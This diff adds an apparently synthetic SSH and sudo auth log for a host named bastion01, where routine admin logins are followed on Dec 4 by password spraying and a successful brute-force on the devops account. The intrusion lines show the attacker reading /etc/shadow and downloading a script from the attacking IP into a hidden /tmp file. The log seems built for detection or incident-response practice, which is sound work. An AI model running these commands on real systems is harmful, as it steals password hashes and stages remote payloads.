@@ -1,0 +1,138 @@
+Nov 27 09:28:07 bastion01 sshd[2029]: Failed password for alice from 10.0.1.31 port 44363 ssh2
+Nov 27 09:28:15 bastion01 sshd[2032]: Accepted publickey for alice from 10.0.1.31 port 53734 ssh2: ED25519 SHA256:x
+Nov 27 09:35:47 bastion01 sshd[2047]: Accepted publickey for alice from 10.0.1.31 port 56266 ssh2: ED25519 SHA256:x
+Nov 27 11:02:22 bastion01 sshd[2022]: Accepted publickey for devops from 10.0.1.20 port 42289 ssh2: ED25519 SHA256:x
+Nov 27 11:04:22 bastion01 sudo[2023]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/docker ps
+Nov 27 11:19:08 bastion01 sshd[2058]: Accepted publickey for rahul from 10.0.1.44 port 51255 ssh2: ED25519 SHA256:x
+Nov 27 11:21:08 bastion01 sudo[2060]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov 27 13:25:23 bastion01 sshd[2050]: Accepted publickey for rahul from 10.0.1.44 port 48140 ssh2: ED25519 SHA256:x
+Nov 27 13:51:48 bastion01 sshd[2068]: Accepted publickey for rahul from 10.0.1.44 port 44980 ssh2: ED25519 SHA256:x
+Nov 27 14:25:17 bastion01 sshd[2036]: Failed password for alice from 10.0.1.31 port 58717 ssh2
+Nov 27 14:25:25 bastion01 sshd[2038]: Accepted publickey for alice from 10.0.1.31 port 52202 ssh2: ED25519 SHA256:x
+Nov 27 16:51:18 bastion01 sshd[2024]: Accepted publickey for devops from 10.0.1.20 port 60664 ssh2: ED25519 SHA256:x
+Nov 27 18:00:16 bastion01 sshd[2009]: Accepted publickey for devops from 10.0.1.21 port 42373 ssh2: ED25519 SHA256:x
+Nov 27 18:02:16 bastion01 sudo[2018]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov 28 18:03:03 bastion01 sshd[2079]: Accepted publickey for rahul from 10.0.1.44 port 60698 ssh2: ED25519 SHA256:x
+Nov 28 18:05:03 bastion01 sudo[2085]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov 28 18:26:33 bastion01 sshd[2070]: Accepted publickey for devops from 10.0.1.21 port 46904 ssh2: ED25519 SHA256:x
+Nov 29 12:57:42 bastion01 sshd[2103]: Accepted publickey for rahul from 10.0.1.44 port 44796 ssh2: ED25519 SHA256:x
+Nov 29 12:59:42 bastion01 sudo[2106]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov 29 16:13:20 bastion01 sshd[2093]: Failed password for alice from 10.0.1.31 port 60434 ssh2
+Nov 29 16:13:28 bastion01 sshd[2096]: Accepted publickey for alice from 10.0.1.31 port 59991 ssh2: ED25519 SHA256:x
+Nov 30 10:07:06 bastion01 sshd[2136]: Accepted publickey for devops from 10.0.1.21 port 60546 ssh2: ED25519 SHA256:x
+Nov 30 10:30:29 bastion01 sshd[2199]: Accepted publickey for rahul from 10.0.1.44 port 54955 ssh2: ED25519 SHA256:x
+Nov 30 10:32:29 bastion01 sudo[2203]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/docker ps
+Nov 30 10:41:53 bastion01 sshd[2152]: Accepted publickey for alice from 10.0.1.31 port 56039 ssh2: ED25519 SHA256:x
+Nov 30 10:43:53 bastion01 sudo[2155]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/docker ps
+Nov 30 10:50:24 bastion01 sshd[2191]: Accepted publickey for rahul from 10.0.1.44 port 45410 ssh2: ED25519 SHA256:x
+Nov 30 10:51:47 bastion01 sshd[2114]: Accepted publickey for devops from 10.0.1.21 port 47147 ssh2: ED25519 SHA256:x
+Nov 30 10:52:24 bastion01 sudo[2196]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Nov 30 10:53:47 bastion01 sudo[2121]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/apt-get update
+Nov 30 12:24:44 bastion01 sshd[2125]: Accepted publickey for devops from 10.0.1.20 port 63752 ssh2: ED25519 SHA256:x
+Nov 30 12:26:44 bastion01 sudo[2131]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov 30 12:41:06 bastion01 sshd[2113]: Accepted publickey for devops from 10.0.1.20 port 47276 ssh2: ED25519 SHA256:x
+Nov 30 13:51:32 bastion01 sshd[2185]: Accepted publickey for rahul from 10.0.1.44 port 52381 ssh2: ED25519 SHA256:x
+Nov 30 13:53:32 bastion01 sudo[2187]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov 30 14:32:05 bastion01 sshd[2144]: Accepted publickey for alice from 10.0.1.31 port 52040 ssh2: ED25519 SHA256:x
+Nov 30 15:14:32 bastion01 sshd[2182]: Accepted publickey for rahul from 10.0.1.44 port 42694 ssh2: ED25519 SHA256:x
+Nov 30 16:41:52 bastion01 sshd[2161]: Failed password for alice from 10.0.1.31 port 44209 ssh2
+Nov 30 16:42:00 bastion01 sshd[2167]: Accepted publickey for alice from 10.0.1.31 port 54109 ssh2: ED25519 SHA256:x
+Nov 30 16:44:00 bastion01 sudo[2176]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec  1 10:22:35 bastion01 sshd[2229]: Accepted publickey for alice from 10.0.1.31 port 61131 ssh2: ED25519 SHA256:x
+Dec  1 11:44:27 bastion01 sshd[2261]: Accepted publickey for rahul from 10.0.1.44 port 58740 ssh2: ED25519 SHA256:x
+Dec  1 11:46:27 bastion01 sudo[2267]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec  1 12:10:10 bastion01 sshd[2240]: Failed password for rahul from 10.0.1.44 port 61330 ssh2
+Dec  1 12:10:18 bastion01 sshd[2241]: Accepted publickey for rahul from 10.0.1.44 port 59851 ssh2: ED25519 SHA256:x
+Dec  1 12:58:14 bastion01 sshd[2234]: Accepted publickey for alice from 10.0.1.31 port 54835 ssh2: ED25519 SHA256:x
+Dec  1 14:42:38 bastion01 sshd[2248]: Accepted publickey for rahul from 10.0.1.44 port 48064 ssh2: ED25519 SHA256:x
+Dec  1 14:44:38 bastion01 sudo[2252]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec  1 14:47:06 bastion01 sshd[2226]: Accepted publickey for devops from 10.0.1.21 port 58840 ssh2: ED25519 SHA256:x
+Dec  1 15:48:40 bastion01 sshd[2205]: Failed password for devops from 10.0.1.20 port 61322 ssh2
+Dec  1 15:48:48 bastion01 sshd[2210]: Accepted publickey for devops from 10.0.1.20 port 52745 ssh2: ED25519 SHA256:x
+Dec  1 15:50:48 bastion01 sudo[2218]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/apt-get update
+Dec  1 16:40:15 bastion01 sshd[2257]: Accepted publickey for rahul from 10.0.1.44 port 50535 ssh2: ED25519 SHA256:x
+Dec  1 16:42:15 bastion01 sudo[2258]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/apt-get update
+Dec  2 11:41:38 bastion01 sshd[2268]: Accepted publickey for devops from 10.0.1.20 port 49146 ssh2: ED25519 SHA256:x
+Dec  2 11:43:38 bastion01 sudo[2272]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/apt-get update
+Dec  2 12:50:13 bastion01 sshd[2299]: Failed password for alice from 10.0.1.31 port 64598 ssh2
+Dec  2 12:50:21 bastion01 sshd[2308]: Accepted publickey for alice from 10.0.1.31 port 62211 ssh2: ED25519 SHA256:x
+Dec  2 12:52:21 bastion01 sudo[2315]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  2 13:26:13 bastion01 sshd[2279]: Accepted publickey for devops from 10.0.1.20 port 51564 ssh2: ED25519 SHA256:x
+Dec  2 14:58:43 bastion01 sshd[2288]: Accepted publickey for alice from 10.0.1.31 port 55596 ssh2: ED25519 SHA256:x
+Dec  2 15:00:43 bastion01 sudo[2291]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec  2 15:14:47 bastion01 sshd[2317]: Accepted publickey for rahul from 10.0.1.44 port 52777 ssh2: ED25519 SHA256:x
+Dec  2 15:42:20 bastion01 sshd[2275]: Accepted publickey for devops from 10.0.1.20 port 57854 ssh2: ED25519 SHA256:x
+Dec  2 16:22:23 bastion01 sshd[2319]: Accepted publickey for rahul from 10.0.1.44 port 61716 ssh2: ED25519 SHA256:x
+Dec  2 16:24:23 bastion01 sudo[2328]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  2 17:56:59 bastion01 sshd[2297]: Accepted publickey for alice from 10.0.1.31 port 54429 ssh2: ED25519 SHA256:x
+Dec  3 10:25:49 bastion01 sshd[2411]: Failed password for rahul from 10.0.1.44 port 45529 ssh2
+Dec  3 10:25:57 bastion01 sshd[2418]: Accepted publickey for rahul from 10.0.1.44 port 62372 ssh2: ED25519 SHA256:x
+Dec  3 10:27:57 bastion01 sudo[2425]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  3 12:04:27 bastion01 sshd[2336]: Failed password for devops from 10.0.1.20 port 64031 ssh2
+Dec  3 12:04:35 bastion01 sshd[2343]: Accepted publickey for devops from 10.0.1.20 port 42144 ssh2: ED25519 SHA256:x
+Dec  3 12:05:50 bastion01 sshd[2369]: Accepted publickey for alice from 10.0.1.31 port 49779 ssh2: ED25519 SHA256:x
+Dec  3 12:07:50 bastion01 sudo[2377]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt-get update
+Dec  3 12:19:53 bastion01 sshd[2350]: Accepted publickey for devops from 10.0.1.20 port 53432 ssh2: ED25519 SHA256:x
+Dec  3 12:25:24 bastion01 sshd[2400]: Accepted publickey for rahul from 10.0.1.44 port 44580 ssh2: ED25519 SHA256:x
+Dec  3 13:36:45 bastion01 sshd[2391]: Accepted publickey for alice from 10.0.1.31 port 62373 ssh2: ED25519 SHA256:x
+Dec  3 13:38:45 bastion01 sudo[2395]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  3 16:38:51 bastion01 sshd[2403]: Accepted publickey for rahul from 10.0.1.44 port 40308 ssh2: ED25519 SHA256:x
+Dec  3 17:10:23 bastion01 sshd[2357]: Accepted publickey for alice from 10.0.1.31 port 48595 ssh2: ED25519 SHA256:x
+Dec  3 17:11:56 bastion01 sshd[2382]: Accepted publickey for alice from 10.0.1.31 port 44473 ssh2: ED25519 SHA256:x
+Dec  3 17:12:23 bastion01 sudo[2361]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  3 17:13:56 bastion01 sudo[2383]:   alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  3 17:22:42 bastion01 sshd[2426]: Accepted publickey for rahul from 10.0.1.44 port 46598 ssh2: ED25519 SHA256:x
+Dec  3 17:24:42 bastion01 sudo[2433]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/apt-get update
+Dec  3 18:19:55 bastion01 sshd[2335]: Accepted publickey for devops from 10.0.1.21 port 51279 ssh2: ED25519 SHA256:x
+Dec  4 02:02:00 bastion01 sshd[2521]: Failed password for invalid user admin from 198.51.100.23 port 40314 ssh2
+Dec  4 02:02:11 bastion01 sshd[2527]: Failed password for invalid user root from 198.51.100.23 port 55576 ssh2
+Dec  4 02:02:22 bastion01 sshd[2530]: Failed password for invalid user oracle from 198.51.100.23 port 62214 ssh2
+Dec  4 02:02:33 bastion01 sshd[2536]: Failed password for invalid user test from 198.51.100.23 port 55253 ssh2
+Dec  4 02:02:44 bastion01 sshd[2543]: Failed password for invalid user ubuntu from 198.51.100.23 port 47631 ssh2
+Dec  4 02:02:55 bastion01 sshd[2547]: Failed password for invalid user postgres from 198.51.100.23 port 42914 ssh2
+Dec  4 02:03:06 bastion01 sshd[2556]: Failed password for devops from 198.51.100.23 port 51000 ssh2
+Dec  4 02:10:00 bastion01 sshd[2563]: Failed password for devops from 203.0.113.66 port 53405 ssh2
+Dec  4 02:10:09 bastion01 sshd[2567]: Failed password for devops from 203.0.113.66 port 44388 ssh2
+Dec  4 02:10:18 bastion01 sshd[2573]: Failed password for devops from 203.0.113.66 port 52150 ssh2
+Dec  4 02:10:27 bastion01 sshd[2581]: Failed password for devops from 203.0.113.66 port 52454 ssh2
+Dec  4 02:10:36 bastion01 sshd[2584]: Failed password for devops from 203.0.113.66 port 51957 ssh2
+Dec  4 02:10:45 bastion01 sshd[2588]: Failed password for devops from 203.0.113.66 port 47293 ssh2
+Dec  4 02:10:54 bastion01 sshd[2590]: Failed password for devops from 203.0.113.66 port 48717 ssh2
+Dec  4 02:11:03 bastion01 sshd[2599]: Failed password for devops from 203.0.113.66 port 41168 ssh2
+Dec  4 02:11:12 bastion01 sshd[2606]: Failed password for devops from 203.0.113.66 port 44456 ssh2
+Dec  4 02:11:21 bastion01 sshd[2613]: Failed password for devops from 203.0.113.66 port 60184 ssh2
+Dec  4 02:11:30 bastion01 sshd[2615]: Failed password for devops from 203.0.113.66 port 61180 ssh2
+Dec  4 02:11:39 bastion01 sshd[2623]: Failed password for devops from 203.0.113.66 port 55386 ssh2
+Dec  4 02:11:48 bastion01 sshd[2632]: Failed password for devops from 203.0.113.66 port 50880 ssh2
+Dec  4 02:11:57 bastion01 sshd[2638]: Failed password for devops from 203.0.113.66 port 51654 ssh2
+Dec  4 02:12:06 bastion01 sshd[2645]: Failed password for devops from 203.0.113.66 port 63082 ssh2
+Dec  4 02:12:15 bastion01 sshd[2648]: Failed password for devops from 203.0.113.66 port 50305 ssh2
+Dec  4 02:12:24 bastion01 sshd[2649]: Failed password for devops from 203.0.113.66 port 55784 ssh2
+Dec  4 02:12:33 bastion01 sshd[2652]: Failed password for devops from 203.0.113.66 port 62165 ssh2
+Dec  4 02:12:42 bastion01 sshd[2658]: Failed password for devops from 203.0.113.66 port 52911 ssh2
+Dec  4 02:12:51 bastion01 sshd[2663]: Failed password for devops from 203.0.113.66 port 43838 ssh2
+Dec  4 02:13:00 bastion01 sshd[2667]: Failed password for devops from 203.0.113.66 port 58030 ssh2
+Dec  4 02:13:09 bastion01 sshd[2671]: Failed password for devops from 203.0.113.66 port 60794 ssh2
+Dec  4 02:13:18 bastion01 sshd[2675]: Failed password for devops from 203.0.113.66 port 63097 ssh2
+Dec  4 02:13:27 bastion01 sshd[2680]: Failed password for devops from 203.0.113.66 port 52098 ssh2
+Dec  4 02:14:37 bastion01 sshd[2685]: Accepted password for devops from 203.0.113.66 port 53311 ssh2
+Dec  4 02:16:00 bastion01 sudo[2688]:   devops : TTY=pts/1 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Dec  4 02:17:00 bastion01 sudo[2690]:   devops : TTY=pts/1 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/curl http://203.0.113.66/x.sh -o /tmp/.x.sh
+Dec  4 09:09:19 bastion01 sshd[2491]: Accepted publickey for alice from 10.0.1.31 port 55577 ssh2: ED25519 SHA256:x
+Dec  4 10:32:28 bastion01 sshd[2441]: Accepted publickey for devops from 10.0.1.21 port 64430 ssh2: ED25519 SHA256:x
+Dec  4 10:34:28 bastion01 sudo[2442]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  4 11:14:53 bastion01 sshd[2467]: Accepted publickey for devops from 10.0.1.21 port 62456 ssh2: ED25519 SHA256:x
+Dec  4 11:16:53 bastion01 sudo[2473]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec  4 11:46:30 bastion01 sshd[2506]: Accepted publickey for rahul from 10.0.1.44 port 46137 ssh2: ED25519 SHA256:x
+Dec  4 12:51:33 bastion01 sshd[2479]: Accepted publickey for alice from 10.0.1.31 port 62017 ssh2: ED25519 SHA256:x
+Dec  4 13:20:45 bastion01 sshd[2497]: Accepted publickey for rahul from 10.0.1.44 port 42722 ssh2: ED25519 SHA256:x
+Dec  4 13:22:45 bastion01 sudo[2498]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec  4 14:06:37 bastion01 sshd[2507]: Failed password for rahul from 10.0.1.44 port 62378 ssh2
+Dec  4 14:06:45 bastion01 sshd[2510]: Accepted publickey for rahul from 10.0.1.44 port 52309 ssh2: ED25519 SHA256:x
+Dec  4 14:08:45 bastion01 sudo[2513]:   rahul : TTY=pts/0 ; PWD=/home/rahul ; USER=root ; COMMAND=/usr/bin/journalctl -u nginx
+Dec  4 16:04:37 bastion01 sshd[2451]: Accepted publickey for devops from 10.0.1.20 port 60963 ssh2: ED25519 SHA256:x
+Dec  4 16:06:37 bastion01 sudo[2453]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Dec  4 17:35:21 bastion01 sshd[2484]: Accepted publickey for alice from 10.0.1.31 port 40147 ssh2: ED25519 SHA256:x
+Dec  4 18:12:01 bastion01 sshd[2457]: Accepted publickey for devops from 10.0.1.21 port 47605 ssh2: ED25519 SHA256:x
+Dec  4 18:14:01 bastion01 sudo[2466]:   devops : TTY=pts/0 ; PWD=/home/devops ; USER=root ; COMMAND=/usr/bin/docker ps
+Dec  4 23:31:00 bastion01 sshd[2699]: Accepted publickey for alice from 10.0.1.31 port 50122 ssh2: ED25519 SHA256:x
